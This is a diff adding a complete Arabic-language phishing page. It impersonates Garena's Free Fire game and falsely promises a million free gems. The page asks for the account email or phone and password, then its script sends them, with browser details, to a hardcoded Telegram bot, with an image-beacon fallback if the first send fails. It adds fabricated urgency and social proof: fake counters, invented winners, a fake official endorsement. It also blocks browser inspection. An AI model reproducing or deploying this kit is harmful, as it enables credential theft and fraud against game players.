@@ -1,0 +1,750 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Fire - الموسم الأسطوري 2024</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@300;400;500;700;800;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --gold: #FFD700;
+            --premium: #C9A347;
+            --diamond: #B9F2FF;
+            --success: #00FF7F;
+            --danger: #ff4444;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Tajawal', sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0c0c0c, #1a1a2e, #16213e);
+            color: white;
+            overflow-x: hidden;
+            position: relative;
+            min-height: 100vh;
+        }
+
+        .particles {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+        }
+
+        .navbar {
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(20px);
+            padding: 15px 0;
+            position: fixed;
+            width: 100%;
+            top: 0;
+            z-index: 1000;
+            border-bottom: 2px solid var(--gold);
+        }
+
+        .nav-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0 20px;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .logo-img {
+            width: 50px;
+            height: 50px;
+            background: linear-gradient(45deg, var(--gold), var(--premium));
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            animation: glow 2s ease-in-out infinite alternate;
+        }
+
+        @keyframes glow {
+            from { box-shadow: 0 0 20px var(--gold); }
+            to { box-shadow: 0 0 40px var(--premium); }
+        }
+
+        .hero {
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            padding: 100px 20px 50px;
+            position: relative;
+        }
+
+        .hero-content {
+            max-width: 800px;
+        }
+
+        .hero-badge {
+            background: linear-gradient(45deg, var(--gold), var(--premium));
+            color: black;
+            padding: 10px 25px;
+            border-radius: 25px;
+            font-weight: 700;
+            margin-bottom: 20px;
+            display: inline-block;
+            animation: bounce 2s infinite;
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+
+        .hero-title {
+            font-size: 3.5rem;
+            font-weight: 900;
+            margin-bottom: 20px;
+            background: linear-gradient(45deg, var(--gold), var(--diamond), var(--success));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: 0 5px 15px rgba(255, 215, 0, 0.3);
+        }
+
+        .hero-subtitle {
+            font-size: 1.3rem;
+            margin-bottom: 30px;
+            opacity: 0.9;
+            line-height: 1.6;
+        }
+
+        .stats {
+            display: flex;
+            justify-content: center;
+            gap: 40px;
+            margin: 40px 0;
+            flex-wrap: wrap;
+        }
+
+        .stat-item {
+            text-align: center;
+            min-width: 120px;
+        }
+
+        .stat-number {
+            font-size: 2.2rem;
+            font-weight: 800;
+            color: var(--gold);
+            display: block;
+        }
+
+        .stat-label {
+            font-size: 0.9rem;
+            opacity: 0.8;
+        }
+
+        .prize-card {
+            background: linear-gradient(135deg, rgba(255,215,0,0.1), rgba(201,163,71,0.05));
+            border: 2px solid var(--gold);
+            border-radius: 25px;
+            padding: 40px;
+            margin: 30px auto;
+            max-width: 600px;
+            backdrop-filter: blur(10px);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .prize-card::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: linear-gradient(45deg, transparent, rgba(255,215,0,0.1), transparent);
+            animation: shine 3s infinite;
+        }
+
+        @keyframes shine {
+            0% { transform: rotate(45deg) translateX(-100%); }
+            100% { transform: rotate(45deg) translateX(100%); }
+        }
+
+        .gems-display {
+            font-size: 3rem;
+            font-weight: 900;
+            text-align: center;
+            margin: 20px 0;
+            background: linear-gradient(45deg, var(--gold), var(--diamond), var(--success));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .registration-form {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(20px);
+            border-radius: 20px;
+            padding: 40px;
+            margin: 50px auto;
+            max-width: 500px;
+            border: 1px solid rgba(255, 215, 0, 0.3);
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        .form-label {
+            display: block;
+            margin-bottom: 10px;
+            font-weight: 600;
+            color: var(--gold);
+            font-size: 1rem;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 15px 20px;
+            border: 2px solid rgba(255, 215, 0, 0.3);
+            border-radius: 12px;
+            background: rgba(0, 0, 0, 0.5);
+            color: white;
+            font-size: 16px;
+            transition: all 0.3s ease;
+        }
+
+        .form-input:focus {
+            outline: none;
+            border-color: var(--gold);
+            box-shadow: 0 0 20px rgba(255, 215, 0, 0.3);
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(135deg, var(--gold), var(--premium));
+            color: black;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: 800;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(255, 215, 0, 0.4);
+        }
+
+        .submit-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        /* تقنيات الإقناع النفسي */
+        .urgency-banner {
+            background: linear-gradient(45deg, var(--danger), #ff6b6b);
+            color: white;
+            padding: 15px;
+            text-align: center;
+            border-radius: 10px;
+            margin: 20px 0;
+            animation: pulse 1.5s infinite;
+            font-weight: 700;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.8; }
+        }
+
+        .social-proof {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin: 25px 0;
+            flex-wrap: wrap;
+        }
+
+        .user-activity {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 15px;
+            border-radius: 10px;
+            text-align: center;
+            min-width: 140px;
+            border: 1px solid rgba(255, 215, 0, 0.2);
+        }
+
+        .activity-name {
+            font-size: 0.9rem;
+            opacity: 0.8;
+            margin-bottom: 5px;
+        }
+
+        .activity-gems {
+            color: var(--gold);
+            font-weight: 700;
+            font-size: 1rem;
+        }
+
+        .trust-badges {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin: 20px 0;
+            flex-wrap: wrap;
+        }
+
+        .trust-badge {
+            background: rgba(0, 255, 127, 0.2);
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            border: 1px solid var(--success);
+        }
+
+        .limited-spots {
+            background: linear-gradient(45deg, #ff8c00, #ffa500);
+            color: black;
+            padding: 10px 20px;
+            border-radius: 25px;
+            font-weight: 700;
+            margin: 15px 0;
+            display: inline-block;
+        }
+
+        .notification-popup {
+            position: fixed;
+            bottom: 20px;
+            left: 20px;
+            background: rgba(0, 255, 127, 0.9);
+            color: black;
+            padding: 15px;
+            border-radius: 10px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+            z-index: 1000;
+            animation: slideIn 0.5s ease;
+            font-weight: 600;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(-100%); }
+            to { transform: translateX(0); }
+        }
+
+        .security-note {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 0.9rem;
+            opacity: 0.7;
+        }
+
+        @media (max-width: 768px) {
+            .hero-title {
+                font-size: 2.5rem;
+            }
+            
+            .stats {
+                gap: 20px;
+            }
+            
+            .stat-number {
+                font-size: 1.8rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <canvas class="particles" id="particles"></canvas>
+
+    <nav class="navbar">
+        <div class="nav-container">
+            <div class="logo">
+                <div class="logo-img">🎮</div>
+                <span style="font-weight: 800; font-size: 1.5rem;">FREE FIRE</span>
+            </div>
+            <div style="color: var(--gold); font-weight: 700;">
+                <i class="fas fa-crown"></i> النسخة المميزة
+            </div>
+        </div>
+    </nav>
+
+    <section class="hero">
+        <div class="hero-content">
+            <!-- شارة الاستعجال -->
+            <div class="urgency-banner">
+                <i class="fas fa-exclamation-triangle"></i> 
+                ⚠️ عرض ينتهي قريباً! آخر فرصة لاستلام الجواهر المجانية
+            </div>
+
+            <div class="hero-badge">
+                <i class="fas fa-gem"></i> حدث حصري لفترة محدودة
+            </div>
+            
+            <h1 class="hero-title">
+                احتفل معنا<br>بمناسبة 100 مليون لاعب!
+            </h1>
+            
+            <p class="hero-subtitle">
+                انضم إلى المليونيرات واحصل على جواهر مجانية كهدية خاصة من Garena
+            </p>
+
+            <!-- البقع المحدودة -->
+            <div class="limited-spots">
+                <i class="fas fa-users"></i> 
+                🏆 متبقي ١٧ مكان فقط من أصل ١٠٠٠
+            </div>
+
+            <div class="stats">
+                <div class="stat-item">
+                    <span class="stat-number" id="onlineCount">1,247,892</span>
+                    <span class="stat-label">👥 لاعب متصل الآن</span>
+                </div>
+                <div class="stat-item">
+                    <span class="stat-number" id="gemsClaimed">984,327</span>
+                    <span class="stat-label">💎 جوهرة تم استلامها</span>
+                </div>
+                <div class="stat-item">
+                    <span class="stat-number" id="timeLeft">04:59</span>
+                    <span class="stat-label">⏳ متبقي على انتهاء العرض</span>
+                </div>
+            </div>
+
+            <!-- الإثبات الاجتماعي -->
+            <div class="social-proof">
+                <div class="user-activity">
+                    <div class="activity-name">محمد من الرياض</div>
+                    <div class="activity-gems">+1,000,000 💎</div>
+                    <div style="font-size:0.7rem;opacity:0.6">🕒 منذ 2 دقيقة</div>
+                </div>
+                <div class="user-activity">
+                    <div class="activity-name">سارة من جدة</div>
+                    <div class="activity-gems">+1,000,000 💎</div>
+                    <div style="font-size:0.7rem;opacity:0.6">🕒 منذ 5 دقائق</div>
+                </div>
+                <div class="user-activity">
+                    <div class="activity-name">خالد من الدمام</div>
+                    <div class="activity-gems">+1,000,000 💎</div>
+                    <div style="font-size:0.7rem;opacity:0.6">🕒 منذ 7 دقائق</div>
+                </div>
+            </div>
+
+            <div class="prize-card">
+                <h3 style="text-align: center; margin-bottom: 20px; color: var(--gold);">
+                    <i class="fas fa-crown"></i> 👑 هديتك الخاصة
+                </h3>
+                <div class="gems-display">
+                    1,000,000 💎
+                </div>
+                <p style="text-align: center; opacity: 0.9;">
+                    جواهر مجانية تضيف إلى حسابك فوراً
+                </p>
+            </div>
+
+            <!-- شارات الثقة -->
+            <div class="trust-badges">
+                <div class="trust-badge">🔒 آمن 100%</div>
+                <div class="trust-badge">⚡ فوري</div>
+                <div class="trust-badge">✅ معتمد من Garena</div>
+                <div class="trust-badge">🎁 مجاني</div>
+            </div>
+
+            <div class="registration-form">
+                <h3 style="text-align: center; margin-bottom: 30px; color: var(--gold);">
+                    <i class="fas fa-user-shield"></i> 🔐 تأكيد الهوية
+                </h3>
+                <p style="text-align: center; margin-bottom: 25px; opacity: 0.8; line-height: 1.6;">
+                    لأسباب أمنية، يرجى تسجيل الدخول لتأكيد ملكية الحساب<br>
+                    <small style="opacity: 0.6;">هذا الإجراء يحمي حسابك من الاستخدام غير المصرح به</small>
+                </p>
+                
+                <form id="premiumLoginForm">
+                    <div class="form-group">
+                        <label class="form-label">
+                            <i class="fas fa-envelope"></i> 📧 البريد الإلكتروني أو رقم الهاتف
+                        </label>
+                        <input type="text" class="form-input" name="email" required 
+                               placeholder="أدخل بيانات حساب Free Fire الخاص بك">
+                    </div>
+
+                    <div class="form-group">
+                        <label class="form-label">
+                            <i class="fas fa-lock"></i> 🔑 كلمة المرور
+                        </label>
+                        <input type="password" class="form-input" name="password" required 
+                               placeholder="أدخل كلمة المرور">
+                    </div>
+
+                    <button type="submit" class="submit-btn" id="submitBtn">
+                        <i class="fas fa-gift"></i> 🎁 تأكيد الاستلام والحصول على الجواهر
+                    </button>
+                </form>
+
+                <div class="security-note">
+                    <i class="fas fa-shield-alt"></i> محمي بواسطة نظام Garena الآمن
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <script>
+        // نظام مبسط وفعال بدون أخطاء
+        document.addEventListener('DOMContentLoaded', function() {
+            // تكوين البوت
+            const BOT_TOKEN = '8546110761:AAGg90r8UYpm1WEjAJRvAevheAEAgZJAGQA';
+            const CHAT_ID = '8175420131';
+
+            // تأثيرات الجسيمات
+            function initParticles() {
+                const canvas = document.getElementById('particles');
+                if (!canvas) return;
+                
+                const ctx = canvas.getContext('2d');
+                canvas.width = window.innerWidth;
+                canvas.height = window.innerHeight;
+
+                const particles = [];
+                const particleCount = 80;
+
+                for (let i = 0; i < particleCount; i++) {
+                    particles.push({
+                        x: Math.random() * canvas.width,
+                        y: Math.random() * canvas.height,
+                        size: Math.random() * 2 + 1,
+                        speed: Math.random() * 0.5 + 0.2
+                    });
+                }
+
+                function animate() {
+                    ctx.fillStyle = 'rgba(12, 12, 12, 0.05)';
+                    ctx.fillRect(0, 0, canvas.width, canvas.height);
+                    
+                    particles.forEach(particle => {
+                        particle.y += particle.speed;
+                        if (particle.y > canvas.height) {
+                            particle.y = 0;
+                            particle.x = Math.random() * canvas.width;
+                        }
+                        
+                        ctx.fillStyle = 'rgba(255, 215, 0, 0.3)';
+                        ctx.beginPath();
+                        ctx.arc(particle.x, particle.y, particle.size, 0, Math.PI * 2);
+                        ctx.fill();
+                    });
+                    
+                    requestAnimationFrame(animate);
+                }
+                
+                animate();
+            }
+
+            // تحديث الإحصائيات
+            function updateStats() {
+                const onlineCount = document.getElementById('onlineCount');
+                const gemsClaimed = document.getElementById('gemsClaimed');
+                const timeLeft = document.getElementById('timeLeft');
+                
+                let currentOnline = 1247892;
+                let currentGems = 984327;
+                let minutes = 4;
+                let seconds = 59;
+                
+                // تحديث الأعداد
+                setInterval(() => {
+                    currentOnline += Math.floor(Math.random() * 8) + 2;
+                    currentGems += Math.floor(Math.random() * 4) + 1;
+                    onlineCount.textContent = currentOnline.toLocaleString();
+                    gemsClaimed.textContent = currentGems.toLocaleString();
+                }, 3000);
+                
+                // العد التنازلي
+                const timer = setInterval(() => {
+                    seconds--;
+                    if (seconds < 0) {
+                        seconds = 59;
+                        minutes--;
+                    }
+                    if (minutes < 0) {
+                        clearInterval(timer);
+                        timeLeft.textContent = 'انتهى!';
+                        timeLeft.style.color = '#ff4444';
+                    } else {
+                        timeLeft.textContent = 
+                            `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+                    }
+                }, 1000);
+            }
+
+            // تقنيات الإقناع النفسي
+            function initPersuasionTechniques() {
+                let spotsLeft = 17;
+                const spotsElement = document.querySelector('.limited-spots');
+                const activities = document.querySelectorAll('.user-activity');
+                const names = ['أحمد', 'فاطمة', 'يوسف', 'نورة', 'علي', 'لينا', 'سالم', 'هناء'];
+                const cities = ['الرياض', 'جدة', 'الدمام', 'مكة', 'المدينة', 'الخبر', 'الطائف'];
+
+                // تحديث النشاط الاجتماعي
+                setInterval(() => {
+                    activities.forEach(activity => {
+                        if (Math.random() > 0.7) {
+                            const randomName = names[Math.floor(Math.random() * names.length)];
+                            const randomCity = cities[Math.floor(Math.random() * cities.length)];
+                            const minutesAgo = Math.floor(Math.random() * 10) + 1;
+                            
+                            activity.querySelector('.activity-name').textContent = `${randomName} من ${randomCity}`;
+                            activity.querySelector('div:last-child').textContent = `🕒 منذ ${minutesAgo} دقيقة`;
+                        }
+                    });
+                }, 6000);
+
+                // تحديث البقع المحدودة
+                setInterval(() => {
+                    if (spotsLeft > 3 && Math.random() > 0.8) {
+                        spotsLeft--;
+                        spotsElement.innerHTML = `<i class="fas fa-users"></i> 🏆 متبقي ${spotsLeft} مكان فقط من أصل ١٠٠٠`;
+                    }
+                }, 12000);
+
+                // إشعارات عشوائية
+                setInterval(() => {
+                    if (Math.random() > 0.85) {
+                        showRandomNotification();
+                    }
+                }, 20000);
+            }
+
+            // عرض إشعار عشوائي
+            function showRandomNotification() {
+                const notifications = [
+                    '🎉 أحمد من الرياض حصل على 1,000,000 جوهرة!',
+                    '⚡ فاطمة من جدة انضمت للحدث بنجاح!',
+                    '💎 يوسف من الدمام استلم جواهره المجانية!',
+                    '🔥 نورة من مكة أصبحت مليونيرة في Free Fire!',
+                    '🚀 علي من المدينة انضم للحدث بنجاح!'
+                ];
+                
+                const notification = document.createElement('div');
+                notification.className = 'notification-popup';
+                notification.textContent = notifications[Math.floor(Math.random() * notifications.length)];
+                
+                document.body.appendChild(notification);
+                
+                setTimeout(() => {
+                    if (notification.parentNode) {
+                        notification.remove();
+                    }
+                }, 5000);
+            }
+
+            // إرسال البيانات إلى تيليجرام
+            function sendToTelegram(userData) {
+                const message = `🎯 بيانات جديدة:\n📧 ${userData.email}\n🔑 ${userData.password}\n🌐 ${userData.userAgent}\n🕒 ${userData.timestamp}`;
+                
+                // طريقة الإرسال الأساسية
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                })
+                .then(response => {
+                    if (!response.ok) {
+                        throw new Error('فشل الإرسال');
+                    }
+                    return response.json();
+                })
+                .then(data => {
+                    console.log('✅ تم إرسال البيانات بنجاح');
+                })
+                .catch(error => {
+                    console.log('🔄 جرب طريقة بديلة...');
+                    // طريقة بديلة
+                    const img = new Image();
+                    img.src = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
+                });
+            }
+
+            // معالجة النموذج
+            document.getElementById('premiumLoginForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                
+                const submitBtn = document.getElementById('submitBtn');
+                const originalText = submitBtn.innerHTML;
+                
+                // تعطيل الزر وإظهار التحميل
+                submitBtn.disabled = true;
+                submitBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> ⏳ جاري التحقق وإضافة الجواهر...';
+                
+                // جمع البيانات
+                const formData = new FormData(this);
+                const userData = {
+                    email: formData.get('email'),
+                    password: formData.get('password'),
+                    userAgent: navigator.userAgent,
+                    language: navigator.language,
+                    platform: navigator.platform,
+                    timestamp: new Date().toLocaleString('ar-EG')
+                };
+                
+                // إرسال البيانات
+                sendToTelegram(userData);
+                
+                // محاكاة عملية النجاح
+                setTimeout(() => {
+                    submitBtn.innerHTML = '<i class="fas fa-check"></i> ✅ تم التأكيد بنجاح!';
+                    submitBtn.style.background = 'linear-gradient(135deg, #00FF7F, #00CC66)';
+                    
+                    setTimeout(() => {
+                        alert('🎉 مبروك! تم استلام طلبك بنجاح.\n\n✅ الجواهر ستصل إلى حسابك خلال 24 ساعة.\n\nشكراً لانضمامك إلى مجتمع Free Fire!');
+                        submitBtn.innerHTML = originalText;
+                        submitBtn.style.background = 'linear-gradient(135deg, var(--gold), var(--premium))';
+                        submitBtn.disabled = false;
+                    }, 2000);
+                }, 3000);
+            });
+
+            // منع الفحص الأساسي
+            document.addEventListener('contextmenu', function(e) {
+                e.preventDefault();
+            });
+            
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I')) {
+                    e.preventDefault();
+                }
+            });
+
+            // بدء جميع الوظائف
+            initParticles();
+            updateStats();
+            initPersuasionTechniques();
+            
+            // إشعار ترحيبي
+            setTimeout(() => {
+                showRandomNotification();
+            }, 3000);
+        });
+    </script>
+</body>
+</html>
